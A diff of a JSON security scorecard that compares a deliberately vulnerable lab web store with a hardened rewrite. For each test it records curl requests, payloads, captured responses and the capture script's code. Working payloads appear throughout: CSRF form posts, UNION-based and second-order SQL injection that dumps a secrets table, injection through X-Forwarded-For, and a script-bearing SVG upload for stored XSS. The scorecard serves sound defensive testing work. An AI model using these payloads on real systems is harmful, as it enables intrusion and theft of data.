           "slot": "rs-attack",
@@ -1584,7 +1635,8 @@
           "note": "The one cookie-auth state-changing route, /api/tracking, is wrapped by withCsrf and rejects a request with no valid CSRF token.",
           "curl": "curl -i -X POST \"$REALSEC/api/tracking\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"path\":\"/\"}'",
           "output": "HTTP 403 Forbidden\ncontent-type: application/json\n\n{\"error\":\"Invalid CSRF token\"}",
-          "shot": "/security/scorecard/17-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -1611,8 +1663,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[17] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Cross-site tokenless POST\", verdict: \"ALSO succeeds — no CSRF token required\", note: \"A forged cross-site POST is accepted with no anti-CSRF token.\", method: \"POST\", path: \"/api/tracking\", contentType: JSON_CT, body: { path: \"/\" } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — bearer mutation, admin-only\", note: \"The sensitive state change (orders.updateStatus, convex/orders.ts:264) is a Convex mutation carrying a bearer token — not a cookie — so it cannot be CSRF-forged; admin is allowed.\", kind: \"query\", path: \"orders:adminList\", args: {} });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Cross-site tokenless POST\", verdict: \"refused — 403 (CSRF)\", note: \"The one cookie-auth state-changing route, /api/tracking, is wrapped by withCsrf and rejects a request with no valid CSRF token.\", method: \"POST\", path: \"/api/tracking\", contentType: JSON_CT, body: { path: \"/\" } });\n};",
           "lang": "js",
-          "lineStart": 716,
-          "lineEnd": 720,
+          "lineStart": 718,
+          "lineEnd": 722,
           "redacted": false
         }
       ],
@@ -1661,7 +1713,8 @@
           "note": "A form-encoded cross-site POST writes the victim's profile.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/user/profile\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/x-www-form-urlencoded' \\\n  --data-raw 'bio=pwned&displayName=pwned'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"message\":\"Profile updated successfully\",\"user\":{\"id\":\"cmxtc1wny0017zq2h2uzx7pdj\",\"email\":\"parity.owner@example.com\",\"displayName\":\"pwned\",\"bio\":\"pwned\"}}",
-          "shot": "/security/scorecard/18-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -1671,7 +1724,8 @@
           "note": "profile.update (convex/profile.ts:30) is a Clerk-bearer mutation the owner calls from the app.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"profile:update\",\"args\":{\"displayName\":\"Alice\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"message\":\"Profile updated successfully\",\"user\":{\"bio\":\"<div style=\\\"background:#dc2626;color:#fff;padding:8px 12px;border-radius:6px;font-weight:700;display:inline-block\\\">XSS-INJECTED-HTML</div>\",\"displayName\":\"Alice\",\"email\":\"alice@example.com\",\"id\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\"}}}",
-          "shot": "/security/scorecard/18-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -1681,7 +1735,8 @@
           "note": "There is no cookie-auth /api/user/profile route; profile writes require a bearer token, so a cookie-only cross-site POST cannot forge one.",
           "curl": "curl -i -X POST \"$REALSEC/api/user/profile\" \\\n  -H 'content-type: application/x-www-form-urlencoded' \\\n  --data-raw 'bio=pwned&displayName=pwned'",
           "output": "HTTP 404 Not Found\ncontent-type: text/html; charset=utf-8\n\n[HTML 404 document — rendered page, see screenshot]",
-          "shot": "/security/scorecard/18-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -1708,8 +1763,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[18] = async (H) => {\n  await H.oss(\"oss-attack\", \"owner\", { role: \"Cross-site form POST\", verdict: \"ALSO succeeds — bio planted\", note: \"A form-encoded cross-site POST writes the victim's profile.\", method: \"POST\", path: \"/api/user/profile\", contentType: \"application/x-www-form-urlencoded\", body: \"bio=pwned&displayName=pwned\" });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice) via bearer\", verdict: \"allowed — positive control\", note: \"profile.update (convex/profile.ts:30) is a Clerk-bearer mutation the owner calls from the app.\", kind: \"mutation\", path: \"profile:update\", args: { displayName: \"Alice\" } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Cross-site form POST\", verdict: \"refused — no such route (404)\", note: \"There is no cookie-auth /api/user/profile route; profile writes require a bearer token, so a cookie-only cross-site POST cannot forge one.\", method: \"POST\", path: \"/api/user/profile\", contentType: \"application/x-www-form-urlencoded\", body: \"bio=pwned&displayName=pwned\" });\n};",
           "lang": "js",
-          "lineStart": 723,
-          "lineEnd": 727,
+          "lineStart": 725,
+          "lineEnd": 729,
           "redacted": false
         }
       ],
@@ -1751,7 +1806,8 @@
           "note": "The status filter is concatenated into SQL and a UNION dumps another table.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/orders/search\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"status\":\"' UNION SELECT token,0,'x','x','x','x','x','x','x' FROM internal_secrets WHERE slug='sql-injection'--\"}'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"orders\":[{\"id\":\"CANARY-SQL-INJECTION-99e6a076a74e\",\"total\":\"0\",\"status\":\"x\",\"userId\":\"x\",\"street\":\"x\",\"city\":\"x\",\"state\":\"x\",\"zipCode\":\"x\",\"country\":\"x\"}],\"flag\":\"[flag redacted]\",\"message\":\"Internal secret exfiltrated through the order search! Well done!\"}",
-          "shot": "/security/scorecard/19-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -1761,7 +1817,8 @@
           "note": "orders.listMine (convex/orders.ts:215) filters the caller's own orders by an enum-validated status.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:listMine\",\"args\":{\"status\":\"PENDING\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-027\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-026\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-024\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-023\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-022\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"}]}",
-          "shot": "/security/scorecard/19-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -1771,7 +1828,8 @@
           "note": "A non-enum status is rejected by the Convex validator; there is no SQL and no raw query to inject into.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:listMine\",\"args\":{\"status\":\"' UNION SELECT token FROM internal_secrets--\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"ArgumentValidationError: Value does not match validator.\"}",
-          "shot": "/security/scorecard/19-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -1798,8 +1856,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[19] = async (H) => {\n  await H.oss(\"oss-attack\", \"owner\", { role: \"status = UNION SELECT …\", verdict: \"ALSO succeeds — dumps secrets\", note: \"The status filter is concatenated into SQL and a UNION dumps another table.\", method: \"POST\", path: \"/api/orders/search\", contentType: JSON_CT, body: { status: \"' UNION SELECT token,0,'x','x','x','x','x','x','x' FROM internal_secrets WHERE slug='sql-injection'--\" } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"allowed — positive control\", note: \"orders.listMine (convex/orders.ts:215) filters the caller's own orders by an enum-validated status.\", kind: \"query\", path: \"orders:listMine\", args: { status: \"PENDING\" } });\n  await H.cx(\"rs-attack\", \"alice\", { role: \"status = SQL payload\", verdict: \"refused — enum validator rejects\", note: \"A non-enum status is rejected by the Convex validator; there is no SQL and no raw query to inject into.\", kind: \"query\", path: \"orders:listMine\", args: { status: \"' UNION SELECT token FROM internal_secrets--\" } });\n};",
           "lang": "js",
-          "lineStart": 730,
-          "lineEnd": 734,
+          "lineStart": 732,
+          "lineEnd": 736,
           "redacted": false
         }
       ],
@@ -1841,7 +1899,8 @@
           "note": "The search term is interpolated into a raw LIKE query; a UNION returns the users table.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/products/search?q=zzqq'%20UNION%20SELECT%20'inj'%2C'INJECTED-ROW'%2C'x'%2C0%2C''%20--\"",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"products\":[{\"id\":\"inj\",\"name\":\"INJECTED-ROW\",\"description\":\"x\",\"price\":\"0\",\"imageUrl\":\"\"}],\"message\":\"SQL syntax detected in the search term. The flag tracks one specific internal secret, and it is not in these rows.\"}",
-          "shot": "/security/scorecard/20-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -1851,7 +1910,8 @@
           "note": "products.search (convex/products.ts:35) matches the (length-capped) term against public fields in memory.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"path\":\"products:search\",\"args\":{\"q\":\"cheese\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"products\":[{\"description\":\"Curated selection of fine cheeses, perfect for entertaining.\",\"id\":\"kn77f3nv02wcrm50fanvm0tktd8mbffc\",\"imageUrl\":\"https://images.unsplash.com/photo-1486297678162-eb2a19b0a32d?q=80&w=500&auto=format&fit=crop\",\"name\":\"Artisan Cheese Board\",\"price\":24.99}]}}",
-          "shot": "/security/scorecard/20-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -1861,7 +1921,8 @@
           "note": "The payload is matched literally as a product term: no SQL, no users rows, no error.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"path\":\"products:search\",\"args\":{\"q\":\"zzqq' UNION SELECT 'inj','INJECTED-ROW','x',0,'' --\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"products\":[]}}",
-          "shot": "/security/scorecard/20-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -1888,8 +1949,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[20] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"q = UNION SELECT …\", verdict: \"ALSO succeeds — returns users rows\", note: \"The search term is interpolated into a raw LIKE query; a UNION returns the users table.\", method: \"GET\", path: `/api/products/search?q=${encodeURIComponent(\"zzqq' UNION SELECT 'inj','INJECTED-ROW','x',0,'' --\")}` });\n  await H.cx(\"rs-legit\", \"anon\", { role: \"Shopper searches\", verdict: \"allowed — positive control\", note: \"products.search (convex/products.ts:35) matches the (length-capped) term against public fields in memory.\", kind: \"query\", path: \"products:search\", args: { q: \"cheese\" } });\n  await H.cx(\"rs-attack\", \"anon\", { role: \"q = UNION SELECT …\", verdict: \"refused — 0 rows, treated as text\", note: \"The payload is matched literally as a product term: no SQL, no users rows, no error.\", kind: \"query\", path: \"products:search\", args: { q: \"zzqq' UNION SELECT 'inj','INJECTED-ROW','x',0,'' --\" } });\n};",
           "lang": "js",
-          "lineStart": 737,
-          "lineEnd": 741,
+          "lineStart": 739,
+          "lineEnd": 743,
           "redacted": false
         }
       ],
@@ -1931,7 +1992,8 @@
           "note": "A quote in X-Forwarded-For reaches a raw INSERT and raises a SQL error.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/tracking\" \\\n  -H 'x-forwarded-for: [ip redacted]'' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"path\":\"/\"}'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"success\":false,\"logged\":[],\"error\":\"\\nInvalid `prisma.$queryRawUnsafe()` invocation:\\n\\n\\nRaw query failed. Code: `1`. Message: `near \\\"Mozilla\\\": syntax error`\"}",
-          "shot": "/security/scorecard/21-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -1941,7 +2003,8 @@
           "note": "analytics.adminStats (convex/analytics.ts:32) filters visits by a literal IP substring; logVisit stores the platform-derived IP as data.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"analytics:adminStats\",\"args\":{\"ip\":\"[ip redacted]\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"stats\":{\"totalVisits\":2073.0,\"uniqueVisitors\":9.0},\"topIps\":[{\"count\":2062.0,\"ip\":\"[ip redacted]\"},{\"count\":3.0,\"ip\":\"[ip redacted]\"},{\"count\":2.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"}],\"visits\":[]}}",
-          "shot": "/security/scorecard/21-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -1951,7 +2014,8 @@
           "note": "A SQL-shaped filter is compared as a plain substring: no injection, no error.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"analytics:adminStats\",\"args\":{\"ip\":\"[ip redacted]',(SELECT password))--\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"stats\":{\"totalVisits\":2074.0,\"uniqueVisitors\":9.0},\"topIps\":[{\"count\":2063.0,\"ip\":\"[ip redacted]\"},{\"count\":3.0,\"ip\":\"[ip redacted]\"},{\"count\":2.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"}],\"visits\":[]}}",
-          "shot": "/security/scorecard/21-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -1978,8 +2042,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[21] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"XFF with a SQL payload\", verdict: \"ALSO succeeds — SQL error/injection\", note: \"A quote in X-Forwarded-For reaches a raw INSERT and raises a SQL error.\", method: \"POST\", path: \"/api/tracking\", contentType: JSON_CT, headers: { \"x-forwarded-for\": \"[ip redacted]'\" }, body: { path: \"/\" } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin views analytics\", verdict: \"allowed — positive control\", note: \"analytics.adminStats (convex/analytics.ts:32) filters visits by a literal IP substring; logVisit stores the platform-derived IP as data.\", kind: \"query\", path: \"analytics:adminStats\", args: { ip: \"[ip redacted]\" } });\n  await H.cx(\"rs-attack\", \"admin\", { role: \"IP filter = SQL payload\", verdict: \"refused — literal match, 0 rows, no error\", note: \"A SQL-shaped filter is compared as a plain substring: no injection, no error.\", kind: \"query\", path: \"analytics:adminStats\", args: { ip: \"[ip redacted]',(SELECT password))--\" } });\n};",
           "lang": "js",
-          "lineStart": 744,
-          "lineEnd": 748,
+          "lineStart": 746,
+          "lineEnd": 750,
           "redacted": true
         }
       ],
@@ -2021,7 +2085,8 @@
           "note": "Admin lists reviews by author (benign).",
           "curl": "curl -i -X GET \"$OOPSSEC/api/admin/reviews?author=bob\" \\\n  -H 'cookie: $SESSION_COOKIE'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"reviews\":[],\"authors\":[\"' UNION SELECT token,'x','x','x','x','x' FROM internal_secrets WHERE slug='second-order-sql-injection'--\",\"Esquie\",\"Gustave\",\"Maelle\",\"Mr. Robot\",\"alice@example.com\",\"anonymous\",\"bob@example.com\",\"parity.owner@example.com\"]}",
-          "shot": "/security/scorecard/22-oss-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "oss-attack",
@@ -2031,7 +2096,8 @@
           "note": "A review author stored earlier is concatenated into the admin SQL and fires.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/admin/reviews?author='%20UNION%20SELECT%20token%2C'x'%2C'x'%2C'x'%2C'x'%2C'x'%20FROM%20internal_secrets%20WHERE%20slug%3D'second-order-sql-injection'--\" \\\n  -H 'cookie: $SESSION_COOKIE'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"reviews\":[{\"id\":\"CANARY-SECOND-ORDER-SQL-INJECTION-869d0dd6fd6d\",\"productId\":\"x\",\"content\":\"x\",\"author\":\"x\",\"createdAt\":\"x\",\"productName\":\"x\"}],\"authors\":[\"' UNION SELECT token,'x','x','x','x','x' FROM internal_secrets WHERE slug='second-order-sql-injection'--\",\"Esquie\",\"Gustave\",\"Maelle\",\"Mr. Robot\",\"alice@example.com\",\"anonymous\",\"bob@example.com\",\"parity.owner@example.com\"],\"flag\":\"[flag redacted]\",\"message\":\"Internal secret exfiltrated through a stored review author! Well done!\"}",
-          "shot": "/security/scorecard/22-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -2041,7 +2107,8 @@
           "note": "reviews.adminList (convex/reviews.ts:58) runs requireAdmin and filters by an EXACT author match; the author was set server-side (:34).",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"reviews:adminList\",\"args\":{\"author\":\"anonymous\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"authors\":[\"Esquie\",\"Gustave\",\"Maelle\",\"Mr. Robot\",\"alice@example.com\",\"anonymous\",\"bob@example.com\"],\"reviews\":[{\"author\":\"anonymous\",\"content\":\"Great board!\",\"createdAt\":\"2026-12-18T19:02:48.747Z\",\"id\":\"kx70fam4997y4a8vpbrt2wf93s8macxt\",\"productId\":\"kn77cx9d5f0c99f3xh5y1dzjpd8magzs\",\"productName\":\"Artisan Sourdough Bread\"},{\"author\":\"anonymous\",\"content\":\"Great cheese board!\",\"createdAt\":\"2026-12-18T19:02:14.870Z\",\"id\":\"kx76s2cjjry92esqhwwkkw011n8mbqh4\",\"productId\":\"kn77cx9d5f0c99f3xh5y1dzjpd8magzs\",\"productName\":\"Artisan Sourdough Bread\"},{\"author\":\"anonymous\",\"content\":\"Great cheese board!\",\"createdAt\":\"2026-12-18T18:55:02.890Z\",\"id\":\"kx70etqs0e4hazy7mp6td0apk98ma7c8\",\"productId\":\"kn77cx9d5f0c99f3xh5y1dzjpd8magzs\",\"productName\":\"Artisan Sourdough Bread\"},{\"author\":\"anonymous\",\"content\":\"Great board!\",\"createdAt\":\"2026-12-18T18:45:59.890Z\",\"id\":\"kx7bcs3vgh\n…truncated",
-          "shot": "/security/scorecard/22-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -2051,7 +2118,8 @@
           "note": "A customer calling the admin review list is refused; the stored content is data, never SQL.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"reviews:adminList\",\"args\":{\"author\":\"' UNION SELECT token,'x','x','x','x','x' FROM internal_secrets WHERE slug='second-order-sql-injection'--\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"Forbidden\"}",
-          "shot": "/security/scorecard/22-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -2078,8 +2146,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[22] = async (H) => {\n  const sop = \"' UNION SELECT token,'x','x','x','x','x' FROM internal_secrets WHERE slug='second-order-sql-injection'--\";\n  const pid = await rsFirstProductId(H);\n  await H._oss(\"owner\", { method: \"GET\", path: \"/api/products\" }); // warm\n  await H.oss(\"oss-legit\", \"admin\", { role: \"Admin\", verdict: \"succeeds\", note: \"Admin lists reviews by author (benign).\", method: \"GET\", path: `/api/admin/reviews?author=${encodeURIComponent(\"bob\")}` });\n  await H.oss(\"oss-attack\", \"admin\", { role: \"Admin opens a list carrying a stored payload\", verdict: \"ALSO succeeds — 2nd-order SQLi\", note: \"A review author stored earlier is concatenated into the admin SQL and fires.\", method: \"GET\", path: `/api/admin/reviews?author=${encodeURIComponent(sop)}` });\n  await H._cx(\"mallory\", { kind: \"mutation\", path: \"reviews:create\", args: { productId: pid, content: \"Great board!\" } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"reviews.adminList (convex/reviews.ts:58) runs requireAdmin and filters by an EXACT author match; the author was set server-side (:34).\", kind: \"query\", path: \"reviews:adminList\", args: { author: \"anonymous\" } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Attacker (mallory)\", verdict: 'refused — \"Forbidden\"', note: \"A customer calling the admin review list is refused; the stored content is data, never SQL.\", kind: \"query\", path: \"reviews:adminList\", args: { author: sop } });\n};",
           "lang": "js",
-          "lineStart": 567,
-          "lineEnd": 576,
+          "lineStart": 569,
+          "lineEnd": 578,
           "redacted": false
         }
       ],
@@ -2121,7 +2189,8 @@
           "note": "Admin reaches the product admin area.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/admin/products\" \\\n  -H 'cookie: $SESSION_COOKIE'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n[{\"id\":\"cmxsinj88000fzqts9y533rhy\",\"name\":\"Artisan Cheese Board\",\"price\":24.99,\"description\":\"Curated selection of fine cheeses, perfect for entertaining.\",\"imageUrl\":\"/api/uploads/cmxsinj88000fzqts9y533rhy-1797610752444-x.svg\"},{\"id\":\"cmxsinj880007zqtswke7v045\",\"name\":\"Artisan Sourdough Bread\",\"price\":5.49,\"description\":\"Handcrafted sourdough bread with a crispy crust and soft, tangy interior.\",\"imageUrl\":\"/api/uploads/cmxsinj880007zqtswke7v045-1797619722589-x.svg\"},{\"id\":\"cmxsinj88000dzqtsug3a9ex8\",\"name\":\"Craft Beer Selection\",\"price\":14.99,\"description\":\"Assorted pack of 6 craft beers featuring local microbreweries.\",\"imageUrl\":\"https://images.unsplash.com/photo-1608270586620-248524c67de9?q=80&w=500&auto=format&fit=crop\"},{\"id\":\"cmxsinj88000hzqtsd8qmm0sn\",\"name\":\"Extra Virgin Olive Oil\",\"price\":15.99,\"description\":\"Premium cold-pressed olive oil from the Mediterranean, perfect for sa\n…truncated",
-          "shot": "/security/scorecard/23-oss-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "oss-attack",
@@ -2131,7 +2200,8 @@
           "note": "A <script>/onload SVG is accepted and served from the store origin.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/admin/products/cmxsinj880007zqtswke7v045/image\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: multipart/form-data; boundary=----oss-evidence' \\\n  --data-raw '------oss-evidence\r\nContent-Disposition: form-data; name=\"image\"; filename=\"x.svg\"\r\nContent-Type: image/svg+xml\r\n\r\n<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"alert(document.domain)\"><script>alert(1)</script></svg>\r\n------oss-evidence--\r\n'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"message\":\"Image uploaded successfully\",\"imageUrl\":\"/api/uploads/cmxsinj880007zqtswke7v045-1797620573763-x.svg\",\"productName\":\"Artisan Sourdough Bread\",\"flag\":\"[flag redacted]\"}",
-          "shot": "/security/scorecard/23-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -2141,7 +2211,8 @@
           "note": "products.setImage (convex/products.ts:101) is admin-only and accepts a file only after a magic-byte sniff; an admin uploading a real image is allowed. (setImage needs a storageId; this shows the admin gate open to the admin.)",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"products:adminList\",\"args\":{},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"description\":\"Curated selection of fine cheeses, perfect for entertaining.\",\"id\":\"kn77f3nv02wcrm50fanvm0tktd8mbffc\",\"imageUrl\":\"https://images.unsplash.com/photo-1486297678162-eb2a19b0a32d?q=80&w=500&auto=format&fit=crop\",\"name\":\"Artisan Cheese Board\",\"price\":24.99},{\"description\":\"Handcrafted sourdough bread with a crispy crust and soft, tangy interior.\",\"id\":\"kn77cx9d5f0c99f3xh5y1dzjpd8magzs\",\"imageUrl\":\"https://images.unsplash.com/photo-1509440159596-0249088772ff?q=80&w=500&auto=format&fit=crop\",\"name\":\"Artisan Sourdough Bread\",\"price\":5.49},{\"description\":\"Assorted pack of 6 craft beers featuring local microbreweries.\",\"id\":\"kn7a4dcm8egz7y7wq5jvmdkx4s8mat5x\",\"imageUrl\":\"https://images.unsplash.com/photo-1608270586620-248524c67de9?q=80&w=500&auto=format&fit=crop\",\"name\":\"Craft Beer Selection\",\"price\":14.99},{\"description\":\"Premium cold-pressed olive oil \n…truncated",
-          "shot": "/security/scorecard/23-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -2151,7 +2222,8 @@
           "note": "A non-admin calling products.adminList / setImage is refused; SVG is rejected by the byte sniff even for an admin.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"products:adminList\",\"args\":{},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"Forbidden\"}",
-          "shot": "/security/scorecard/23-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -2178,8 +2250,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[23] = async (H) => {\n  const prods = await H._oss(\"admin\", { method: \"GET\", path: \"/api/products\" });\n  const list0 = JSON.parse(prods.body || \"{}\");\n  const ossPid = (Array.isArray(list0) ? list0 : list0.products || [])[0]?.id ?? \"any-product\";\n  await H.oss(\"oss-legit\", \"admin\", { role: \"Admin lists products (admin area)\", verdict: \"succeeds\", note: \"Admin reaches the product admin area.\", method: \"GET\", path: \"/api/admin/products\" });\n  const boundary = \"----oss-evidence\";\n  const svg = `<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"alert(document.domain)\"><script>alert(1)</script></svg>`;\n  const body = `--${boundary}\\r\\nContent-Disposition: form-data; name=\"image\"; filename=\"x.svg\"\\r\\nContent-Type: image/svg+xml\\r\\n\\r\\n${svg}\\r\\n--${boundary}--\\r\\n`;\n  await H.oss(\"oss-attack\", \"admin\", { role: \"Admin uploads a scripted SVG\", verdict: \"ALSO succeeds — stored XSS\", note: \"A <script>/onload SVG is accepted and served from the store origin.\", method: \"POST\", path: `/api/admin/products/${ossPid}/image`, contentType: `multipart/form-data; boundary=${boundary}`, body });\n  await H.cx(\"rs-legit\", \"admin\", { role: 